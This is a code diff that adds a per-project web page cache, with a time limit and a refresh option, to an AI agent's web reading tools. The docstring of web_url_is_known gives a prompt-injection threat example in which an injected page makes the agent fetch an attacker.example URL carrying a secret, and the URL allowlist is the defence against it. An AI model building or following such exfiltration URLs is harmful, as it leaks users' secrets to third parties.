@@ -8,6 +8,7 @@ import re
 import socket
 from collections import OrderedDict
 from dataclasses import dataclass
+from datetime import datetime
 from functools import partial
 from io import BytesIO
 from typing import TYPE_CHECKING, Dict, List, Optional, Tuple
@@ -24,8 +25,10 @@ from markitdown import MarkItDown
 from pypdf import PdfReader
 
 from common.api_keys import brave_api_key, tavily_api_key
+from common.conf.manager import ConfigManager
 from common.exceptions import ToolExecutionError
 from common.web_url import normalize_public_web_url as _normalize_web_url
+from core.knowledge.web_page_cache import WebPageCache
 
 try:
     from duckduckgo_search import DDGS
@@ -234,6 +237,8 @@ class _WebPageSnapshot:
     text: str
     content_hash: str
     html_canonical_url: str | None = None
+    # When the copy came from the project's web cache: when it was fetched.
+    cached_at: datetime | None = None
 
 
 @dataclass(frozen=True)
@@ -245,6 +250,7 @@ class _WebPdfSnapshot:
     title: str | None
     pages: tuple[str | None, ...]
     content_hash: str
+    cached_at: datetime | None = None
 
 
 def _web_page_error(message: str, *, retryable: bool = False) -> ToolExecutionError:
@@ -1101,9 +1107,11 @@ class WebTools:
 
     async def web_url_is_known(self, url: str) -> bool:
         """Whether a URL came from somewhere other than the model's own choice:
-        a search result or a page read in this run, the user's messages, or a
-        saved link. An injected page could otherwise have the agent read
-        https://attacker.example/?data=<secret> and leak it in the request."""
+        a search result or a page read in this run, the user's messages, a
+        saved link, or a page in the project's web cache. An injected page
+        could otherwise have the agent read https://attacker.example/?data=<secret>
+        and leak it in the request. A cached page passed this check when it
+        was first read, so reading it again sends nothing new."""
 
         wanted = _comparable_url(url)
         if not wanted:
@@ -1128,6 +1136,17 @@ class WebTools:
                 links = []
             if any(wanted == _comparable_url(link.get("url", "")) for link in links):
                 return True
+        cache = self._web_page_cache()
+        ttl_days = self._web_cache_ttl_days()
+        if cache is not None and ttl_days > 0:
+            try:
+                normalized = _normalize_web_url(url)
+            except ValueError:
+                return False
+            try:
+                return await cache.is_known(normalized, ttl_days=ttl_days)
+            except Exception:
+                logger.exception("Web page cache lookup failed")
         return False
 
     async def read_web_page(
@@ -1137,9 +1156,16 @@ class WebTools:
         max_lines: int = _WEB_PAGE_MAX_LINES,
         query: str | None = None,
         page_number: int | None = None,
+        refresh: bool = False,
     ) -> List[Dict]:
-        """Read a bounded HTML/text range or one page of an external PDF."""
+        """Read a bounded HTML/text range or one page of an external PDF.
 
+        A page read in the last few days comes from this project's web cache
+        unless ``refresh`` asks for the live page.
+        """
+
+        if not isinstance(refresh, bool):
+            raise _web_page_error("refresh must be true or false")
         if start_line is not None and not _positive_int(start_line):
             raise _web_page_error("start_line must be a one-based positive integer")
         if page_number is not None and not _positive_int(page_number):
@@ -1169,17 +1195,52 @@ class WebTools:
                 "to send the link in a message if they want it read."
             )
 
-        snapshot = self._get_web_page_snapshot(requested_url)
+        snapshot = None if refresh else self._get_web_page_snapshot(requested_url)
+        if snapshot is None and not refresh:
+            snapshot = await self._cached_web_page_snapshot(requested_url)
+            if snapshot is not None:
+                self._store_web_page_snapshot(snapshot)
+                self._remember_page_links(snapshot)
         if snapshot is None:
             snapshot = await self._fetch_web_page_snapshot(requested_url)
             self._store_web_page_snapshot(snapshot)
-            # A link written on a page the run read may be followed: its exact
-            # URL was not built by the model, so it cannot carry the user's data.
-            texts = snapshot.pages if isinstance(snapshot, _WebPdfSnapshot) else (snapshot.text,)
-            self._remember_result_urls([
-                {"url": found} for text in texts for found in _URL_IN_TEXT.findall(text or "")
-            ])
+            await self._cache_web_page_snapshot(snapshot)
+            self._remember_page_links(snapshot)
 
+        results = self._read_web_snapshot(
+            snapshot,
+            start_line=start_line,
+            max_lines=max_lines,
+            query=query,
+            page_number=page_number,
+        )
+        if snapshot.cached_at is not None:
+            fetched_at = snapshot.cached_at.isoformat(timespec="minutes")
+            for result in results:
+                result["fetched_at"] = fetched_at
+                result["note"] = (
+                    f"Read from this project's copy of the page, fetched {fetched_at}. "
+                    "Call again with refresh=true if the live page may have changed."
+                )
+        return results
+
+    def _remember_page_links(self, snapshot: _WebPageSnapshot | _WebPdfSnapshot) -> None:
+        # A link written on a page the run read may be followed: its exact
+        # URL was not built by the model, so it cannot carry the user's data.
+        texts = snapshot.pages if isinstance(snapshot, _WebPdfSnapshot) else (snapshot.text,)
+        self._remember_result_urls([
+            {"url": found} for text in texts for found in _URL_IN_TEXT.findall(text or "")
+        ])
+
+    def _read_web_snapshot(
+        self,
+        snapshot: _WebPageSnapshot | _WebPdfSnapshot,
+        *,
+        start_line: int | None,
+        max_lines: int,
+        query: str | None,
+        page_number: int | None,
+    ) -> List[Dict]:
         if isinstance(snapshot, _WebPdfSnapshot):
             return self._read_web_pdf_page(
                 snapshot,
@@ -1351,6 +1412,79 @@ class WebTools:
             return None
         _, _, _, start_index, end_index, match_index = best_match
         return start_index + 1, end_index, match_index + 1
+
+    @staticmethod
+    def _web_cache_ttl_days() -> int:
+        try:
+            return ConfigManager.get().config.developer_settings.web_cache.ttl_days
+        except RuntimeError:  # no configuration loaded: keep pages in the run only
+            return 0
+
+    def _web_page_cache(self) -> WebPageCache | None:
+        postgres = getattr(self, "postgres", None)
+        user_name = getattr(self, "user_name", None)
+        project_id = getattr(self, "project_id", None)
+        if postgres is None or not user_name or not project_id:
+            return None
+        return WebPageCache(postgres, user_name=user_name, project_id=project_id)
+
+    async def _cached_web_page_snapshot(
+        self, url: str
+    ) -> _WebPageSnapshot | _WebPdfSnapshot | None:
+        """A copy of the page from this project's web cache, if still live."""
+        cache = self._web_page_cache()
+        ttl_days = self._web_cache_ttl_days()
+        if cache is None or ttl_days <= 0:
+            return None
+        try:
+            row = await cache.get(url, ttl_days=ttl_days)
+        except Exception:
+            # The cache only saves a fetch; reading live is always correct.
+            logger.exception("Web page cache read failed; fetching the page")
+            return None
+        if row is None:
+            return None
+        if row["kind"] == "pdf":
+            return _WebPdfSnapshot(
+                requested_url=url,
+                final_url=row["final_url"],
+                title=row.get("title"),
+                pages=tuple(row["pdf_pages"]),
+                content_hash=row["content_hash"],
+                cached_at=row["fetched_at"],
+            )
+        return _WebPageSnapshot(
+            requested_url=url,
+            final_url=row["final_url"],
+            title=row.get("title"),
+            text=row["page_text"],
+            content_hash=row["content_hash"],
+            html_canonical_url=row.get("html_canonical_url"),
+            cached_at=row["fetched_at"],
+        )
+
+    async def _cache_web_page_snapshot(
+        self, snapshot: _WebPageSnapshot | _WebPdfSnapshot
+    ) -> None:
+        """Keep a freshly fetched page for later runs of this project."""
+        cache = self._web_page_cache()
+        ttl_days = self._web_cache_ttl_days()
+        if cache is None or ttl_days <= 0:
+            return
+        is_pdf = isinstance(snapshot, _WebPdfSnapshot)
+        try:
+            await cache.put(
+                final_url=snapshot.final_url,
+                requested_urls=[snapshot.requested_url],
+                content_hash=snapshot.content_hash,
+                title=snapshot.title,
+                page_text=None if is_pdf else snapshot.text,
+                pdf_pages=snapshot.pages if is_pdf else None,
+                html_canonical_url=None if is_pdf else snapshot.html_canonical_url,
+                ttl_days=ttl_days,
+            )
+        except Exception:
+            logger.exception("Web page cache write failed; the read is unaffected")
 
     def _get_web_page_snapshot(
         self, url: str
